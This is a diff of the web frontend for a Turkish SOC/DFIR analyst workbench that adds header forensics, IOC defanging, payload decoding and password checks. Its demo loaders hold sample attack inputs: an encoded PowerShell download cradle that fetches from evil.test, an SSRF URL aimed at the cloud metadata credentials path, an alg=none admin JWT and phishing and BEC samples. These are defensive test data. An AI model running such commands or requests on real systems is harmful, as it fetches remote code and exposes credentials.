@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>SiberKalkan — Bireysel Siber Güvenlik & KVKK Mahremiyet Konsolu</title>
+  <title>SiberKalkan v4 — SOC & DFIR Analist İş İstasyonu</title>
   <style>
     :root {
       --bg: #0b1120;
@@ -29,16 +29,16 @@
       min-height: 100vh;
       line-height: 1.5;
     }
-    .container { max-width: 1060px; margin: 0 auto; padding: 28px 20px 60px; }
+    .container { max-width: 1180px; margin: 0 auto; padding: 26px 20px 60px; }
     header {
       display: flex;
       justify-content: space-between;
       align-items: center;
       flex-wrap: wrap;
       gap: 16px;
-      padding-bottom: 20px;
+      padding-bottom: 18px;
       border-bottom: 1px solid var(--border);
-      margin-bottom: 24px;
+      margin-bottom: 20px;
     }
     .brand { display: flex; align-items: center; gap: 14px; }
     .logo {
@@ -47,7 +47,7 @@
       display: grid; place-items: center; font-weight: 800; color: #05101c; font-size: 18px;
     }
     h1 { margin: 0; font-size: 21px; letter-spacing: -0.02em; }
-    .subtitle { margin: 2px 0 0; font-size: 13px; color: var(--muted); }
+    .subtitle { margin: 2px 0 0; font-size: 12.5px; color: var(--muted); }
     .status-pill {
       display: inline-flex; align-items: center; gap: 8px;
       padding: 6px 12px; border-radius: 999px; font-size: 12px; font-weight: 600;
@@ -56,11 +56,11 @@
     .dot { width: 8px; height: 8px; border-radius: 50%; background: var(--accent); }
 
     .tabs {
-      display: grid; grid-template-columns: repeat(3, 1fr); gap: 10px; margin-bottom: 22px;
+      display: grid; grid-template-columns: repeat(auto-fit, minmax(152px, 1fr)); gap: 8px; margin-bottom: 20px;
     }
     .tab-btn {
       background: var(--panel); color: var(--muted); border: 1px solid var(--border);
-      border-radius: 10px; padding: 13px 14px; cursor: pointer; text-align: left;
+      border-radius: 10px; padding: 11px 12px; cursor: pointer; text-align: left;
       transition: all 0.15s ease; font-family: inherit;
     }
     .tab-btn:hover { border-color: #3b5278; color: var(--text); }
@@ -68,8 +68,8 @@
       background: var(--panel-2); color: var(--text);
       border-color: var(--accent); box-shadow: 0 0 0 1px rgba(16,185,129,0.25);
     }
-    .tab-title { display: block; font-weight: 700; font-size: 14px; margin-bottom: 3px; }
-    .tab-desc { display: block; font-size: 12px; color: var(--muted); }
+    .tab-title { display: block; font-weight: 700; font-size: 13px; margin-bottom: 2px; }
+    .tab-desc { display: block; font-size: 11px; color: var(--muted); line-height: 1.3; }
 
     .card {
       background: var(--panel); border: 1px solid var(--border);
@@ -79,24 +79,33 @@
     .panel-section.active { display: block; }
 
     label { display: block; font-size: 13px; font-weight: 600; margin-bottom: 8px; color: #cbd5e1; }
-    textarea, input[type="file"] {
+    textarea, input[type="file"], input[type="password"], input[type="text"], select {
       width: 100%; background: #0a101d; color: var(--text);
-      border: 1px solid var(--border); border-radius: 8px; padding: 12px;
+      border: 1px solid var(--border); border-radius: 8px; padding: 11px 12px;
       font-family: 'Consolas', 'Courier New', monospace; font-size: 13px;
     }
-    textarea { min-height: 125px; resize: vertical; }
-    textarea:focus { outline: none; border-color: var(--accent); }
+    select { width: auto; min-width: 210px; font-family: inherit; }
+    textarea { min-height: 130px; resize: vertical; }
+    textarea:focus, input[type="password"]:focus, input[type="text"]:focus, select:focus { outline: none; border-color: var(--accent); }
+
+    .pw-row { display: flex; gap: 8px; align-items: center; }
+    .pw-row input { flex: 1; }
 
     .actions { display: flex; flex-wrap: wrap; gap: 10px; margin-top: 14px; align-items: center; }
     .btn {
-      padding: 10px 16px; border-radius: 8px; border: 1px solid transparent;
-      font-weight: 600; font-size: 13px; cursor: pointer; font-family: inherit;
+      padding: 9px 15px; border-radius: 8px; border: 1px solid transparent;
+      font-weight: 600; font-size: 13px; cursor: pointer; font-family: inherit; text-decoration: none;
     }
     .btn-primary { background: var(--accent); color: #05131f; }
     .btn-primary:hover { filter: brightness(1.08); }
     .btn-ghost { background: transparent; color: var(--muted); border-color: var(--border); }
     .btn-ghost:hover { color: var(--text); border-color: #475569; }
     .btn-warn { background: var(--warn-soft); color: var(--warn); border-color: rgba(245,158,11,0.35); }
+    .pivot-link {
+      display: inline-block; padding: 3px 8px; border-radius: 6px; font-size: 11px; font-weight: 600;
+      color: var(--info); border: 1px solid rgba(56,189,248,0.35); text-decoration: none; margin: 2px;
+    }
+    .pivot-link:hover { background: rgba(56,189,248,0.12); }
 
     .result-box {
       margin-top: 20px; border-top: 1px solid var(--border); padding-top: 18px; display: none;
@@ -110,7 +119,7 @@
     .score-header.safe { background: var(--accent-soft); border-color: rgba(16,185,129,0.4); }
     .score-header.medium { background: var(--warn-soft); border-color: rgba(245,158,11,0.4); }
     .score-header.critical { background: var(--danger-soft); border-color: rgba(239,68,68,0.45); }
-    .score-num { font-size: 26px; font-weight: 800; }
+    .score-num { font-size: 25px; font-weight: 800; }
     .badge {
       display: inline-block; padding: 3px 9px; border-radius: 6px; font-size: 11px;
       font-weight: 700; text-transform: uppercase; letter-spacing: 0.04em;
@@ -126,22 +135,29 @@
       padding: 10px 12px; font-size: 13px; display: flex; justify-content: space-between; gap: 10px; align-items: flex-start;
     }
     .kv-grid {
-      display: grid; grid-template-columns: repeat(auto-fit, minmax(210px, 1fr));
+      display: grid; grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
       gap: 10px; margin: 12px 0;
     }
     .kv {
       background: #0d1526; border: 1px solid var(--border); border-radius: 8px; padding: 10px 12px;
     }
     .kv-label { font-size: 11px; color: var(--muted); text-transform: uppercase; letter-spacing: 0.04em; }
-    .kv-val { font-size: 13px; font-weight: 600; margin-top: 3px; word-break: break-all; font-family: 'Consolas', monospace; }
+    .kv-val { font-size: 12.5px; font-weight: 600; margin-top: 3px; word-break: break-all; font-family: 'Consolas', monospace; }
 
-    .split { display: grid; grid-template-columns: 1fr 1fr; gap: 14px; }
+    table { width: 100%; border-collapse: collapse; margin-top: 10px; font-size: 12.5px; }
+    th, td { border: 1px solid var(--border); padding: 8px 10px; text-align: left; vertical-align: top; }
+    th { background: #0d1526; color: var(--muted); font-size: 11px; text-transform: uppercase; }
+    td { font-family: 'Consolas', monospace; word-break: break-all; }
+
     .divider { margin: 18px 0; border: 0; border-top: 1px dashed var(--border); }
-    footer {
-      margin-top: 28px; text-align: center; font-size: 12px; color: var(--muted);
-    }
-    @media (max-width: 760px) {
-      .tabs, .split { grid-template-columns: 1fr; }
+    footer { margin-top: 28px; text-align: center; font-size: 12px; color: var(--muted); }
+
+    @media print {
+      body { background: #ffffff !important; color: #111827 !important; }
+      .tabs, .actions, textarea, input, select, label, .divider, .status-pill { display: none !important; }
+      .card, .kv, .signal-item, .score-header, th, td { background: #ffffff !important; color: #111827 !important; border-color: #cbd5e1 !important; }
+      .result-box.visible { border-top: none; margin-top: 0; }
+      .badge { border: 1px solid #94a3b8; color: #111827 !important; background: #f1f5f9 !important; }
     }
   </style>
 </head>
@@ -151,85 +167,169 @@
       <div class="brand">
         <div class="logo">SK</div>
         <div>
-          <h1>SiberKalkan — Bireysel Siber Güvenlik & KVKK Konsolu</h1>
-          <p class="subtitle">Sıfır Kalıcı Kayıt • Algoritmik DLP • Quishing & Türkçe Sosyal Mühendislik • Magic-Bytes & Metadata Arındırma</p>
+          <h1>SiberKalkan v4 — SOC & DFIR Analist İş İstasyonu</h1>
+          <p class="subtitle">SSRF Korumalı • Rate-Limited • TLS & SPF/DMARC • KVKK DLP • Dosya & Metadata • K-Anonymity • Header DFIR • IOC Pivot • CyberChef</p>
         </div>
       </div>
-      <span class="status-pill"><span class="dot"></span>Yerel RAM Analiz Modu (KVKK Uyumlu)</span>
+      <span class="status-pill"><span class="dot"></span>RAM-Only + SSRF & OWASP Korumalı</span>
     </header>
 
     <div class="tabs">
       <button class="tab-btn active" onclick="switchTab('phish', this)">
-        <span class="tab-title">1. Link, Mesaj & QR (Quishing)</span>
-        <span class="tab-desc">Türkçe sosyal mühendislik, marka taklidi, OWASP başlıkları</span>
+        <span class="tab-title">1. Link, QR & TLS</span>
+        <span class="tab-desc">Oltalama, SSRF, SSL & SPF/DMARC</span>
+      </button>
+      <button class="tab-btn" onclick="switchTab('headers', this)">
+        <span class="tab-title">2. E-Posta Header</span>
+        <span class="tab-desc">DFIR hop zinciri & spoofing</span>
+      </button>
+      <button class="tab-btn" onclick="switchTab('ioc', this)">
+        <span class="tab-title">3. IOC & Pivot</span>
+        <span class="tab-desc">IP/Hash/CVE ayıklama & Defang</span>
+      </button>
+      <button class="tab-btn" onclick="switchTab('chef', this)">
+        <span class="tab-title">4. CyberChef / JWT</span>
+        <span class="tab-desc">Base64, PowerShell & JWT denetim</span>
       </button>
       <button class="tab-btn" onclick="switchTab('dlp', this)">
-        <span class="tab-title">2. Yapay Zekâ & KVKK Maskeleme</span>
-        <span class="tab-desc">TCKN, IBAN MOD-97, Luhn kart ve yüksek entropili secret DLP</span>
+        <span class="tab-title">5. KVKK / LLM DLP</span>
+        <span class="tab-desc">TCKN, IBAN, Luhn & secret maske</span>
       </button>
       <button class="tab-btn" onclick="switchTab('file', this)">
-        <span class="tab-title">3. Dosya Güvenliği & Metadata</span>
-        <span class="tab-desc">Magic-bytes sahteciliği, SHA-256, entropi & üst veri temizleme</span>
+        <span class="tab-title">6. Dosya & Metadata</span>
+        <span class="tab-desc">Magic-bytes, EICAR & EXIF temizle</span>
+      </button>
+      <button class="tab-btn" onclick="switchTab('password', this)">
+        <span class="tab-title">7. Parola (HIBP)</span>
+        <span class="tab-desc">K-Anonymity ihlal & CSPRNG</span>
       </button>
     </div>
 
-    <!-- MODÜL 1: LİNK, SOSYAL MÜHENDİSLİK VE QR -->
+    <!-- 1. LİNK, QR, TLS & SPF/DMARC -->
     <section id="tab-phish" class="panel-section active">
       <div class="card">
         <label for="phish-input">Şüpheli SMS, E-posta Metni veya Web Bağlantısı</label>
-        <textarea id="phish-input" placeholder="Örn: Hakkınızda icra dosyası açıldı, son gün içinde e-devlet üzerinden doğrulayın: http://turk1ye-edevlet-giris.com/dosya"></textarea>
+        <textarea id="phish-input" placeholder="Örn: https://www.turkiye.gov.tr veya şüpheli bir oltalama SMS metni..."></textarea>
         <div class="actions">
           <button class="btn btn-primary" onclick="runPhishAnalysis()">Güvenlik Analizini Başlat</button>
-          <button class="btn btn-ghost" onclick="loadPhishDemo()">Canlı Demo: Oltalama SMS Yükle</button>
+          <button class="btn btn-ghost" onclick="loadPhishDemo()">Demo: Oltalama SMS</button>
+          <button class="btn btn-ghost" onclick="loadSsrfDemo()">Demo: SSRF Saldırısı Test Et</button>
           <label style="display:inline-flex;align-items:center;gap:6px;margin:0;font-weight:500;cursor:pointer;">
-            <input type="checkbox" id="phish-net" checked /> Canlı Yönlendirme & OWASP Header Denetimi
+            <input type="checkbox" id="phish-net" checked /> Canlı TLS, SPF/DMARC & OWASP
           </label>
         </div>
-
         <hr class="divider" />
-        <label for="qr-file">veya QR Kod Görseli Yükle (Quishing — Linki Açmadan Analiz)</label>
+        <label for="qr-file">veya QR Kod Görseli Yükle (Quishing — Açmadan Analiz)</label>
         <div class="actions" style="margin-top:6px;">
           <input type="file" id="qr-file" accept="image/*" style="max-width:420px;" />
-          <button class="btn btn-warn" onclick="runQrDecode()">QR Kodu Güvenli Çözümle</button>
+          <button class="btn btn-warn" onclick="runQrDecode()">QR Kodu Çözümle</button>
         </div>
-
         <div id="phish-result" class="result-box"></div>
       </div>
     </section>
 
-    <!-- MODÜL 2: LLM & KVKK DLP MASKELEME -->
+    <!-- 2. E-POSTA HEADER DFIR -->
+    <section id="tab-headers" class="panel-section">
+      <div class="card">
+        <label for="headers-input">Ham E-Posta Başlıkları (Gmail: "Orijinali Göster" / Outlook: "İleti Kaynağını Görüntüle")</label>
+        <textarea id="headers-input" placeholder="Received: from ...&#10;Authentication-Results: ...&#10;From: ...&#10;Reply-To: ..."></textarea>
+        <div class="actions">
+          <button class="btn btn-primary" onclick="runHeaderAnalysis()">Adli Başlık Analizini Başlat</button>
+          <button class="btn btn-ghost" onclick="loadHeaderDemo()">Demo: Sahte Banka BEC Başlığı Yükle</button>
+        </div>
+        <div id="headers-result" class="result-box"></div>
+      </div>
+    </section>
+
+    <!-- 3. IOC ÇIKARICI, DEFANG & THREAT INTEL PIVOT -->
+    <section id="tab-ioc" class="panel-section">
+      <div class="card">
+        <label for="ioc-input">Ham Olay Logu, Güvenlik Duvarı Çıktısı veya Tehdit Raporu Metni</label>
+        <textarea id="ioc-input" placeholder="IP, domain, URL, MD5/SHA-256 hash veya CVE içeren ham log yapıştırın..."></textarea>
+        <div class="actions">
+          <button class="btn btn-primary" onclick="runIocExtract()">IOC'leri Ayıkla & Defang Et</button>
+          <button class="btn btn-ghost" onclick="loadIocDemo()">Demo: Örnek SOC Olay Logu Yükle</button>
+        </div>
+        <div id="ioc-result" class="result-box"></div>
+      </div>
+    </section>
+
+    <!-- 4. MINI-CYBERCHEF / JWT / POWERSHELL -->
+    <section id="tab-chef" class="panel-section">
+      <div class="card">
+        <label for="chef-input">Gizlenmiş Payload, Base64, Hex, URL-Encode, JWT Token veya PowerShell -EncodedCommand</label>
+        <textarea id="chef-input" placeholder="Örn: powershell -nop -w hidden -enc ... veya eyJhbGciOiJub25lIn0..."></textarea>
+        <div class="actions">
+          <select id="chef-mode">
+            <option value="auto">Otomatik Algıla (Önerilen)</option>
+            <option value="jwt">JWT Token Analizi (Zafiyet Denetimi)</option>
+            <option value="powershell">PowerShell -EncodedCommand (UTF-16LE)</option>
+            <option value="base64">Base64 Çöz</option>
+            <option value="url">URL-Encode (%xx) Çöz</option>
+            <option value="hex">Hex (Onaltılık) Çöz</option>
+            <option value="refang">Defang -> Refang (hxxp[.] -> http.)</option>
+          </select>
+          <button class="btn btn-primary" onclick="runChefDecode()">Güvenle Çözümle</button>
+          <button class="btn btn-ghost" onclick="loadJwtDemo()">Demo: Zafiyetli JWT (alg=none)</button>
+          <button class="btn btn-ghost" onclick="loadPsDemo()">Demo: Gizli PowerShell Saldırısı</button>
+        </div>
+        <div id="chef-result" class="result-box"></div>
+      </div>
+    </section>
+
+    <!-- 5. KVKK & LLM DLP -->
     <section id="tab-dlp" class="panel-section">
       <div class="card">
         <label for="dlp-input">Yapay Zekâya (ChatGPT / Gemini) veya Dış Platforma Göndereceğin Metin</label>
-        <textarea id="dlp-input" placeholder="Örn: Müşteri TCKN: 10000000146, IBAN: TR33 0006 1005 1978 6457 8413 26, API_KEY=ghp_aBcDeFgHiJkLmNoPqRsTuVwXyZ123456"></textarea>
+        <textarea id="dlp-input" placeholder="TCKN, IBAN, kredi kartı veya API anahtarı içeren metni yapıştırın..."></textarea>
         <div class="actions">
           <button class="btn btn-primary" onclick="runDlpMask()">Hassas Verileri Tara & Maskele</button>
-          <button class="btn btn-ghost" onclick="loadDlpDemo()">Canlı Demo: KVKK Sızıntı Metni Yükle</button>
+          <button class="btn btn-ghost" onclick="loadDlpDemo()">Demo: KVKK Sızıntı Metni</button>
         </div>
         <div id="dlp-result" class="result-box"></div>
       </div>
     </section>
 
-    <!-- MODÜL 3: DOSYA GÜVENLİĞİ & METADATA ARINDIRMA -->
+    <!-- 6. DOSYA GÜVENLİĞİ & METADATA -->
     <section id="tab-file" class="panel-section">
       <div class="card">
         <label for="sec-file">Şüpheli Dosya veya Üst Verisi Temizlenecek Belge (PDF, PNG, JPEG, EXE vb.)</label>
         <input type="file" id="sec-file" />
         <div class="actions">
           <button class="btn btn-primary" onclick="runFileAnalysis()">Dosyayı Çalıştırmadan Analiz Et</button>
-          <button class="btn btn-warn" id="sanitize-btn" style="display:none;" onclick="downloadSanitized()">Gizli Üst Verileri (Metadata) Temizle & İndir</button>
+          <button class="btn btn-warn" id="sanitize-btn" style="display:none;" onclick="downloadSanitized()">Metadata Temizle & İndir</button>
         </div>
         <div id="file-result" class="result-box"></div>
       </div>
     </section>
 
+    <!-- 7. PAROLA & HIBP K-ANONYMITY -->
+    <section id="tab-password" class="panel-section">
+      <div class="card">
+        <label for="pw-input">Test Edilecek Parola (K-Anonymity: Parolanın kendisi asla internete gönderilmez)</label>
+        <div class="pw-row">
+          <input type="password" id="pw-input" placeholder="Test etmek istediğin bir parola yaz..." autocomplete="off" />
+          <button class="btn btn-ghost" type="button" onclick="togglePwVisibility()">Göster / Gizle</button>
+        </div>
+        <div class="actions">
+          <button class="btn btn-primary" onclick="runPasswordAnalysis()">Parolayı Analiz Et</button>
+          <button class="btn btn-warn" onclick="generatePassword()">Güçlü Parola Üret (CSPRNG)</button>
+          <button class="btn btn-ghost" onclick="loadWeakPwDemo()">Demo: Sızdırılmış Parola</button>
+          <label style="display:inline-flex;align-items:center;gap:6px;margin:0;font-weight:500;cursor:pointer;">
+            <input type="checkbox" id="pw-hibp" checked /> Canlı HIBP K-Anonymity
+          </label>
+        </div>
+        <div id="pw-result" class="result-box"></div>
+      </div>
+    </section>
+
     <footer>
-      SiberKalkan v2.0 • Tüm analizler bellekte (RAM) yürütülür; hiçbir kişisel veri veya dosya diske ya da üçüncü parti sunuculara kaydedilmez.
+      SiberKalkan v4.0 SOC Workbench • Sıfır Kalıcı Veri (RAM-Only) • SSRF Korumalı • OWASP Sıkılaştırılmış
     </footer>
   </div>
 
   <script>
-    const lastReports = { phish: null, dlp: null, file: null };
+    const lastReports = { phish: null, headers: null, ioc: null, chef: null, dlp: null, file: null, password: null };
 
     function downloadJsonReport(key, filename) {
       const payload = lastReports[key];
@@ -258,10 +358,51 @@
       document.getElementById('phish-input').value =
         "ACİL BİLDİRİM: Hakkınızda HGS borcu nedeniyle icra dosyası açılmıştır. Son gün 24 saat içinde e-Devlet üzerinden ödeme yapın: http://ptt-karg0-dogrulama.com/giris";
     }
-
+    function loadSsrfDemo() {
+      document.getElementById('phish-input').value = "http://169.254.169.254/latest/meta-data/iam/security-credentials/";
+    }
+    function loadHeaderDemo() {
+      document.getElementById('headers-input').value =
+`Received: from mail.kurumsal-hedef.com (198.51.100.10) by mx.google.com; Tue, 30 Dec 2026 11:22:01 +0000
+Received: from unknown-relay.ru (185.220.101.44) by mail.kurumsal-hedef.com; Tue, 30 Dec 2026 11:21:55 +0000
+Authentication-Results: mx.google.com; spf=fail (sender IP 185.220.101.44); dkim=fail; dmarc=fail
+From: "Ziraat Bankasi Guvenlik" <bildirim@ziraatbank-guvenlik.com>
+Reply-To: tahsilat@hizli-odeme-destek.xyz
+Return-Path: <bounce@mailer-992.ru>
+To: kullanici@ornek.edu.tr
+Subject: ACIL: Hesabiniz Bloke Edildi
+Date: Tue, 30 Dec 2026 14:21:50 +0300`;
+    }
+    function loadIocDemo() {
+      document.getElementById('ioc-input').value =
+`[ALERT] Şüpheli bağlantı tespit edildi: hxxps://cdn-update[.]evil-c2[.]net/dropper.bin
+Kaynak IP: 185.220.101.44 -> İç Sunucu: 10.0.12.5
+SHA256: 44d88612fea8a8f36de82e1278abb02f44d88612fea8a8f36de82e1278abb02f
+Zafiyet: CVE-2024-3094 | Saldırgan e-postası: ops@evil-c2.net`;
+    }
+    function loadJwtDemo() {
+      document.getElementById('chef-mode').value = 'jwt';
+      document.getElementById('chef-input').value =
+        'eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZG1pbiIsInJvbGUiOiJzdXBlcnVzZXIiLCJleHAiOjE2MDAwMDAwMDB9.';
+    }
+    function loadPsDemo() {
+      document.getElementById('chef-mode').value = 'powershell';
+      // UTF-16LE Base64: IEX (New-Object Net.WebClient).DownloadString('http://evil.test/p.ps1')
+      document.getElementById('chef-input').value =
+        'powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AZQB2AGkAbAAuAHQAZQBzAHQALwBwAC4AcABzADEAJwApAA==';
+    }
     function loadDlpDemo() {
       document.getElementById('dlp-input').value =
         "Merhaba, staj raporumu düzeltir misin?\nAd: Ali Yılmaz | TCKN: 10000000146 | Tel: 0532 123 45 67\nIBAN: TR33 0006 1005 1978 6457 8413 26\nGitHub Token: ghp_9xK2mP7qR4tV8wZ1aB3cD5eF6gH7jK8lM9nO\nE-posta: ali.yilmaz@ornek.edu.tr";
+    }
+    function loadWeakPwDemo() {
+      const inp = document.getElementById('pw-input');
+      inp.value = 'Istanbul123!';
+      inp.type = 'text';
+    }
+    function togglePwVisibility() {
+      const inp = document.getElementById('pw-input');
+      inp.type = inp.type === 'password' ? 'text' : 'password';
     }
 
     async function runPhishAnalysis() {
@@ -271,10 +412,8 @@
       if (!text) return alert('Lütfen bir metin veya bağlantı girin.');
       box.innerHTML = '<p style="color:#94a3b8;">Analiz ediliyor...</p>';
       box.classList.add('visible');
-
       const res = await fetch('/api/analyze-text', {
-        method: 'POST',
-        headers: {'Content-Type': 'application/json'},
+        method: 'POST', headers: {'Content-Type': 'application/json'},
         body: JSON.stringify({text, enable_network: enableNet})
       });
       const data = await res.json();
@@ -289,7 +428,6 @@
         <div style="font-size:18px;font-weight:800;">${esc(data.level)}</div></div>
         <div class="score-num">${data.score}/100</div>
       </div>`;
-
       if (data.social_signals && data.social_signals.length) {
         html += `<div style="font-weight:700;font-size:13px;margin-bottom:6px;">Sosyal Mühendislik Bulguları</div><ul class="signal-list">`;
         data.social_signals.forEach(s => {
@@ -297,7 +435,6 @@
         });
         html += `</ul>`;
       }
-
       if (data.urls && data.urls.length) {
         data.urls.forEach(u => {
           html += `<div style="margin-top:16px;padding:14px;border:1px solid #24324a;border-radius:10px;background:#0d1526;">
@@ -321,11 +458,19 @@
                 <div class="kv"><div class="kv-label">Geçerlilik Bitişi</div><div class="kv-val">${esc(t.expires)} (${t.days_remaining} gün)</div></div>
               </div>`;
             } else {
-              html += `<p style="color:#fca5a5;font-size:12px;margin:8px 0 0;"><strong>TLS/SSL Hatası:</strong> ${esc(t.error)}</p>`;
+              html += `<p style="color:#fca5a5;font-size:12px;margin:8px 0 0;"><strong>TLS/SSL:</strong> ${esc(t.error)}</p>`;
             }
           }
+          if (u.email_auth && u.email_auth.ok) {
+            const e = u.email_auth;
+            html += `<div style="margin-top:10px;font-size:12px;color:#94a3b8;"><strong>E-Posta Koruması (DNS DoH):</strong>
+              <span class="badge ${e.spf_present ? 'safe' : 'critical'}" style="margin:2px;">${e.spf_present ? '✓' : '✗'} SPF ${e.spf_strict ? '(-all)' : ''}</span>
+              <span class="badge ${e.dmarc_present ? (e.dmarc_policy === 'none' ? 'medium' : 'safe') : 'critical'}" style="margin:2px;">${e.dmarc_present ? '✓' : '✗'} DMARC (p=${esc(e.dmarc_policy)})</span>
+              <div style="margin-top:4px;color:#cbd5e1;">${esc(e.summary)}</div>
+            </div>`;
+          }
           if (u.owasp_headers && u.owasp_headers.length) {
-            html += `<div style="margin-top:10px;font-size:12px;color:#94a3b8;"><strong>OWASP Güvenlik Başlıkları:</strong> ` +
+            html += `<div style="margin-top:10px;font-size:12px;color:#94a3b8;"><strong>OWASP Başlıkları:</strong> ` +
               u.owasp_headers.map(h => `<span class="badge ${h.present ? 'safe' : 'medium'}" style="margin:2px;">${h.present ? '✓' : '✗'} ${esc(h.header)}</span>`).join(' ') +
               `</div>`;
           }
@@ -333,7 +478,10 @@
         });
       }
       lastReports.phish = data;
-      html += `<div class="actions"><button class="btn btn-ghost" onclick="downloadJsonReport('phish', 'siberkalkan_link_raporu.json')">JSON Raporu İndir</button></div>`;
+      html += `<div class="actions">
+        <button class="btn btn-ghost" onclick="downloadJsonReport('phish', 'siberkalkan_link_raporu.json')">JSON Raporu İndir</button>
+        <button class="btn btn-ghost" onclick="window.print()">PDF / Yazdır</button>
+      </div>`;
       box.innerHTML = html;
     }
 
@@ -343,14 +491,141 @@
       if (!input.files.length) return alert('Lütfen bir QR kod görseli seçin.');
       const form = new FormData();
       form.append('file', input.files[0]);
-      box.innerHTML = '<p style="color:#94a3b8;">QR kod güvenli şekilde çözümleniyor...</p>';
+      box.innerHTML = '<p style="color:#94a3b8;">QR kod çözümleniyor...</p>';
       box.classList.add('visible');
-
       const res = await fetch('/api/decode-qr', { method: 'POST', body: form });
       const data = await res.json();
       if (!res.ok) { box.innerHTML = `<p style="color:#fca5a5;">${esc(data.error)}</p>`; return; }
-      const qrBanner = `<div class="kv" style="margin-bottom:14px;"><div class="kv-label">QR Kodun Gizli İçeriği (Açılmadan Okundu)</div><div class="kv-val">${esc(data.decoded_text)}</div></div>`;
+      const qrBanner = `<div class="kv" style="margin-bottom:14px;"><div class="kv-label">QR Kodun Gizli İçeriği</div><div class="kv-val">${esc(data.decoded_text)}</div></div>`;
       renderPhishResult(data.analysis, box, qrBanner);
+    }
+
+    async function runHeaderAnalysis() {
+      const headers = document.getElementById('headers-input').value.trim();
+      const box = document.getElementById('headers-result');
+      if (!headers) return alert('Lütfen ham e-posta başlıklarını yapıştırın.');
+      const res = await fetch('/api/analyze-headers', {
+        method: 'POST', headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({headers})
+      });
+      const data = await res.json();
+      box.classList.add('visible');
+      if (!res.ok) { box.innerHTML = `<p style="color:#fca5a5;">${esc(data.error)}</p>`; return; }
+
+      const s = data.summary;
+      const a = data.auth_results;
+      const badgeCls = v => v === 'pass' ? 'safe' : (v === 'fail' || v === 'softfail' ? 'critical' : 'medium');
+
+      let html = `<div class="score-header ${esc(data.status)}">
+        <div><div style="font-size:12px;color:#cbd5e1;">E-POSTA BAŞLIK ADLİ ANALİZİ (DFIR)</div>
+        <div style="font-size:18px;font-weight:800;">${esc(data.level)}</div></div>
+        <div class="score-num">${data.score}/100</div>
+      </div>
+      <div class="kv-grid">
+        <div class="kv"><div class="kv-label">From (Görünür Gönderen)</div><div class="kv-val">${esc(s.from)}</div></div>
+        <div class="kv"><div class="kv-label">Reply-To (Yanıt Adresi)</div><div class="kv-val">${esc(s.reply_to)}</div></div>
+        <div class="kv"><div class="kv-label">Return-Path (Zarf Adresi)</div><div class="kv-val">${esc(s.return_path)}</div></div>
+        <div class="kv"><div class="kv-label">Kimlik Doğrulama</div><div class="kv-val">
+          <span class="badge ${badgeCls(a.spf)}">SPF: ${esc(a.spf)}</span>
+          <span class="badge ${badgeCls(a.dkim)}">DKIM: ${esc(a.dkim)}</span>
+          <span class="badge ${badgeCls(a.dmarc)}">DMARC: ${esc(a.dmarc)}</span>
+        </div></div>
+      </div>`;
+
+      if (data.signals.length) {
+        html += `<ul class="signal-list">` + data.signals.map(sig =>
+          `<li class="signal-item"><div><strong>${esc(sig.category)}</strong><div style="color:#94a3b8;font-size:12px;">${esc(sig.detail)}</div></div><span class="badge ${esc(sig.severity)}">+${sig.points}</span></li>`
+        ).join('') + `</ul>`;
+      } else {
+        html += `<p style="color:#6ee7b7;font-size:13px;">Başlık doğrulamalarında sahtecilik göstergesi saptanmadı.</p>`;
+      }
+
+      if (data.hops && data.hops.length) {
+        html += `<div style="margin-top:16px;font-weight:700;font-size:13px;">Sunucu Atlama Zinciri (Received Hops: ${data.hop_count})</div>
+        <table><thead><tr><th>#</th><th>Gönderen (From)</th><th>Alan (By)</th><th>IP Adresleri</th><th>Zaman</th></tr></thead><tbody>` +
+        data.hops.map(h => `<tr><td>${h.hop}</td><td>${esc(h.from_host)}</td><td>${esc(h.by_host)}</td><td>${esc((h.ips || []).join(', ') || '-')}</td><td>${esc(h.timestamp || '-')}</td></tr>`).join('') +
+        `</tbody></table>`;
+      }
+
+      lastReports.headers = data;
+      html += `<div class="actions">
+        <button class="btn btn-ghost" onclick="downloadJsonReport('headers', 'siberkalkan_header_dfir.json')">JSON Raporu İndir</button>
+        <button class="btn btn-ghost" onclick="window.print()">PDF / Yazdır</button>
+      </div>`;
+      box.innerHTML = html;
+    }
+
+    async function runIocExtract() {
+      const text = document.getElementById('ioc-input').value.trim();
+      const box = document.getElementById('ioc-result');
+      if (!text) return alert('Lütfen ham log veya olay metni girin.');
+      const res = await fetch('/api/extract-iocs', {
+        method: 'POST', headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({text})
+      });
+      const data = await res.json();
+      box.classList.add('visible');
+      if (!res.ok) { box.innerHTML = `<p style="color:#fca5a5;">${esc(data.error)}</p>`; return; }
+
+      const c = data.counts;
+      let html = `<div class="kv-grid">
+        <div class="kv"><div class="kv-label">Toplam IOC</div><div class="kv-val">${data.total}</div></div>
+        <div class="kv"><div class="kv-label">URL / Domain</div><div class="kv-val">${c.urls} URL • ${c.domains} Domain</div></div>
+        <div class="kv"><div class="kv-label">IP / Hash</div><div class="kv-val">${c.ips} IP • ${c.hashes} Hash</div></div>
+        <div class="kv"><div class="kv-label">CVE / E-posta</div><div class="kv-val">${c.cves} CVE • ${c.emails} E-posta</div></div>
+      </div>`;
+
+      if (data.items.length) {
+        html += `<table><thead><tr><th>Tür</th><th>Güvenli (Defanged) Gösterge</th><th>Threat Intel Pivot</th></tr></thead><tbody>` +
+          data.items.map(it => `<tr>
+            <td><span class="badge medium">${esc(it.type)}</span></td>
+            <td>${esc(it.defanged)}</td>
+            <td>${(it.pivots || []).map(p => `<a class="pivot-link" href="${esc(p.url)}" target="_blank" rel="noopener noreferrer">${esc(p.name)} ↗</a>`).join('') || '-'}</td>
+          </tr>`).join('') + `</tbody></table>`;
+      }
+
+      html += `<label style="margin-top:14px;">SOC Olay Raporu İçin Hazır Defanged Liste</label>
+        <textarea id="ioc-defang-out" readonly style="min-height:95px;">${esc(data.defanged_report)}</textarea>
+        <div class="actions">
+          <button class="btn btn-primary" onclick="navigator.clipboard.writeText(document.getElementById('ioc-defang-out').value)">Defanged Listeyi Kopyala</button>
